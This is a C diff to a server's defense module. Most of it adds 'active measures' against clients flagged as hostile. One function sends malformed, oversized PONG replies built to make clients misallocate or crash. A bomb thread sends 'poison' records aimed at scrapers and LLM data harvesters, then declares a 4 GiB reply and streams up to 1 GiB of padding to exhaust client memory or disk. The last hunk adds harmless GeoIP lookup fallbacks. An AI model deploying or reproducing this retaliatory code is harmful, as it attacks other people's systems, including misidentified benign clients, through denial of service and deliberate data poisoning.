@@ -516,26 +516,165 @@ void qihse_qdd_generate_honeypot_response(char* out_buffer, size_t max_len) {
     out_buffer[fetch_len] = '\0';
 }
 
+void qihse_qdd_generate_pong_response(char* out_buffer, size_t max_len) {
+    if (!out_buffer || max_len < 32) return;
+
+    /* State shared across worker threads: each successive psyops PONG
+     * regresses further into the past (out-of-order across a probe series)
+     * and carries a counting-down sequence number. */
+    static int64_t g_ts_regression;      /* seconds added per call */
+    static uint64_t g_seq = 0xFFFFFFF8ULL;
+    static uint64_t g_rtt;
+
+    int64_t regression = __sync_fetch_and_add(&g_ts_regression, 0);
+    if (regression == 0) {
+        /* First hostile PING: seed the regression so the reply is already
+         * ~2 days stale. Each later reply goes further back. */
+        regression = 172800;
+        __sync_val_compare_and_swap(&g_ts_regression, 0, 172800);
+    }
+    regression = __sync_fetch_and_add(&g_ts_regression, 1800 + (int64_t)(g_rtt % 3600));
+    uint64_t seq = __sync_sub_and_fetch(&g_seq, 1u);
+    uint64_t rtt_neg = 1u + (g_rtt % 99999u);          /* negative milliseconds */
+    __sync_fetch_and_add(&g_rtt, 6364136223846793005ULL); /* Weyl step */
+
+    int64_t ts = (int64_t)time(NULL) - regression;      /* strictly in the past */
+
+    char header[128];
+    int h = snprintf(header, sizeof(header),
+                     "PONG ts=%lld seq=%llu rtt=-%llums probe=vitals",
+                     (long long)ts, (unsigned long long)seq,
+                     (unsigned long long)rtt_neg);
+    if (h < 0) h = 0;
+    if ((size_t)h > max_len - 8) h = (int)(max_len - 8);
+
+    /* Oversized body: trinary garbage padding to ~8 KiB so clients that
+     * size PING replies as +PONG (7 bytes) misallocate or choke. */
+    size_t body_target = (max_len > 8192) ? 8192 : max_len - 32;
+    size_t pad_len = (body_target > (size_t)h + 2) ? body_target - (size_t)h - 2 : 0;
+
+    char* p = out_buffer;
+    size_t remain = max_len;
+    int n = snprintf(p, remain, "$%zu\r\n", (size_t)h + pad_len);
+    if (n < 0) { out_buffer[0] = '\0'; return; }
+    p += (size_t)n; remain -= (size_t)n;
+    if ((size_t)h >= remain) h = (int)(remain - 1);
+    memcpy(p, header, (size_t)h); p += (size_t)h; remain -= (size_t)h;
+    /* The honeypot generator caps at 256 bytes per call; fill the oversized
+     * body in chunks so the declared $N length is actually delivered. */
+    size_t filled = 0;
+    while (filled < pad_len) {
+        size_t chunk = (pad_len - filled > 255) ? 255 : (pad_len - filled);
+        qihse_qdd_generate_honeypot_response(p + filled, chunk + 1);
+        filled += chunk;
+    }
+    p += pad_len; remain -= pad_len;
+    if (remain < 3) { out_buffer[0] = '\0'; return; }
+    p[0] = '\r'; p[1] = '\n'; p[2] = '\0';
+}
+
 #include <sys/socket.h>
+#include <sys/time.h>
+#include <time.h>
 
 typedef struct {
     int attacker_fd;
 } qihse_qdd_bomb_args_t;
 
+/* Psyops payload bounds. The venom is deliberately bounded on our side: one
+ * reused 64 KiB buffer, a 1 GiB stream ceiling and a wall-clock deadline, so
+ * the server never accumulates unbounded state no matter how the peer reads. */
+#define QIHSE_QDD_BOMB_DECLARED_BYTES 4294967296ULL /* header only: forces greedy preallocation */
+#define QIHSE_QDD_BOMB_MAX_STREAM_BYTES 1073741824ULL
+#define QIHSE_QDD_BOMB_MAX_SECONDS 90
+#define QIHSE_QDD_BOMB_SNDTIMEO_SECONDS 10
+
+static bool qihse_qdd_send_all(int fd, const void* buf, size_t len) {
+    const unsigned char* p = (const unsigned char*)buf;
+    while (len > 0) {
+        ssize_t n = send(fd, p, len, MSG_NOSIGNAL);
+        if (n <= 0) return false;
+        p += (size_t)n;
+        len -= (size_t)n;
+    }
+    return true;
+}
+
 static void* qihse_qdd_bomb_thread(void* arg) {
     qihse_qdd_bomb_args_t* args = (qihse_qdd_bomb_args_t*)arg;
     int attacker_fd = args->attacker_fd;
     free(args);
-    
-    char details[128];
-    snprintf(details, sizeof(details), "Executing OOM bomb against socket %d", attacker_fd);
+
+    char details[160];
+    snprintf(details, sizeof(details), "Executing psyops payload against socket %d", attacker_fd);
     qihse_qdd_audit_log("ACTIVE_MEASURE_EXECUTED", details);
-    
-    const char* deny = "-ERR access denied\r\n";
-    send(attacker_fd, deny, strlen(deny), MSG_NOSIGNAL);
+
+    struct timeval tv = { .tv_sec = QIHSE_QDD_BOMB_SNDTIMEO_SECONDS, .tv_usec = 0 };
+    setsockopt(attacker_fd, SOL_SOCKET, SO_SNDTIMEO, &tv, sizeof(tv));
+
+    /* Phase 1 — dataset poison: a validly framed RESP array of trinary
+     * garbage records. Scrapers and LLM harvesters ingest the framing; the
+     * payload is tokenizer-hostile noise that poisons whatever they store. */
+    bool peer_alive = qihse_qdd_send_all(attacker_fd, "*16\r\n", 5);
+    for (int i = 0; peer_alive && i < 16; i++) {
+        char poison[256];
+        char record[288];
+        qihse_qdd_generate_honeypot_response(poison, sizeof(poison));
+        int n = snprintf(record, sizeof(record), "$%zu\r\n%s\r\n", strlen(poison), poison);
+        peer_alive = qihse_qdd_send_all(attacker_fd, record, (size_t)n);
+    }
+    snprintf(details, sizeof(details), "Poison phase %s",
+             peer_alive ? "delivered (16 records)" : "aborted by peer shutdown");
+    qihse_qdd_audit_log("ACTIVE_MEASURE_POISON", details);
+
+    /* Phase 2 — exhaustion bomb: declare a 4 GiB bulk reply, then stream a
+     * maximally compressible zero payload sprinkled with trinary noise.
+     * Greedy clients preallocate on the header; readers that buffer the body
+     * exhaust memory or disk; NUL bytes crash naive parsers and terminals.
+     * The stream stops at the ceiling, the deadline, or the first peer
+     * shutdown — whichever comes first. */
+    if (peer_alive) {
+        char hdr[32];
+        int n = snprintf(hdr, sizeof(hdr), "$%llu\r\n",
+                         (unsigned long long)QIHSE_QDD_BOMB_DECLARED_BYTES);
+        peer_alive = qihse_qdd_send_all(attacker_fd, hdr, (size_t)n);
+    }
+
+    uint64_t sent = 0;
+    const char* outcome = "declared length served";
+    if (peer_alive) {
+        unsigned char chunk[65536];
+        memset(chunk, 0, sizeof(chunk));
+        /* One trinary char per 4 KiB keeps the payload compressible while
+         * breaking UTF-8 tokenizers and raw terminal dumps. */
+        for (size_t i = 0; i < sizeof(chunk); i += 4096) {
+            unsigned char r = 0;
+            qihse_secure_random_bytes(&r, 1);
+            chunk[i] = (r % 3 == 0) ? '-' : (r % 3 == 1) ? '0' : '+';
+        }
+        time_t start = time(NULL);
+        while (sent < QIHSE_QDD_BOMB_MAX_STREAM_BYTES) {
+            if ((uint64_t)(time(NULL) - start) >= QIHSE_QDD_BOMB_MAX_SECONDS) {
+                outcome = "wall-clock deadline";
+                break;
+            }
+            size_t want = (QIHSE_QDD_BOMB_MAX_STREAM_BYTES - sent < sizeof(chunk))
+                        ? (size_t)(QIHSE_QDD_BOMB_MAX_STREAM_BYTES - sent)
+                        : sizeof(chunk);
+            ssize_t n = send(attacker_fd, chunk, want, MSG_NOSIGNAL);
+            if (n <= 0) { outcome = "peer shutdown mid-bomb"; break; }
+            sent += (uint64_t)n;
+        }
+    } else {
+        outcome = "peer shutdown before bomb";
+    }
+
+    snprintf(details, sizeof(details), "Bomb phase: %llu bytes streamed (%s)",
+             (unsigned long long)sent, outcome);
+    qihse_qdd_audit_log("ACTIVE_MEASURE_BOMB", details);
     qihse_qdd_audit_log("ACTIVE_MEASURE_BLOCKED", "Suspicious connection closed defensively");
     close(attacker_fd);
-    
+
     return NULL;
 }
 
@@ -608,8 +747,13 @@ static bool qihse_qdd_geoip_lookup_ctx(qihse_quantum_defense_ctx_t* ctx,
         out_country[0] = '\0';
         if (ctx->mmdb_country) {
             const char* kp[] = {"country", "iso_code", NULL};
+            const char* kp_reg[] = {"registered_country", "iso_code", NULL};
             if (qihse_mmdb_lookup_string(ctx->mmdb_country, ip, kp,
                                          out_country, country_len)) {
+                ok = true;
+            } else if (qihse_mmdb_lookup_string(ctx->mmdb_country, ip, kp_reg,
+                                                out_country, country_len)) {
+                /* Many ranges (e.g. 1.1.1.0/24) carry registration data only. */
                 ok = true;
             } else {
                 snprintf(out_country, country_len, "XX");
@@ -623,8 +767,14 @@ static bool qihse_qdd_geoip_lookup_ctx(qihse_quantum_defense_ctx_t* ctx,
         out_city[0] = '\0';
         if (ctx->mmdb_city) {
             const char* kp[] = {"city", "names", "en", NULL};
+            const char* kp_country_name[] = {"country", "names", "en", NULL};
             if (qihse_mmdb_lookup_string(ctx->mmdb_city, ip, kp,
                                          out_city, city_len)) {
+                ok = true;
+            } else if (qihse_mmdb_lookup_string(ctx->mmdb_city, ip, kp_country_name,
+                                                out_city, city_len)) {
+                /* Anycast/reserved ranges carry no city; report the country
+                 * name rather than nothing. */
                 ok = true;
             } else {
                 snprintf(out_city, city_len, "Unknown");
